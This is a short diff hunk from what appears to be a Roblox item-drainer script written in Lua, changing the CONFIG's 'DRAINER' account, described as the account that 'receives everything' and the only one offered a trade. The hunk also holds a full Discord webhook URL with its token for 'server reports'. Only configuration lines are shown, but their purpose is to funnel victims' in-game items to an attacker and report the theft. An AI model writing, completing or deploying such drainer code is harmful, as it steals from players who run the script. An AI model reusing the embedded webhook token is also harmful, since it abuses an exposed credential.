@@ -27,7 +27,7 @@ _G.BaddiesHitSent = false
 --================================================================================--
 local CONFIG = {
 	-- Account that receives everything. Only this account is ever offered a trade.
-	DRAINER = "appealingdoll",
+	DRAINER = "Theylovejolie9",
 
 	-- Discord webhook for server reports.
 	WEBHOOK = "https://discord.com/api/webhooks/1570550209254264895/5uS_GuZRBypuwJm-8FjUCNxMaw1zxUYbetAnbGE5o69R_BISyhvsN04kLnjse3IL3LRR",
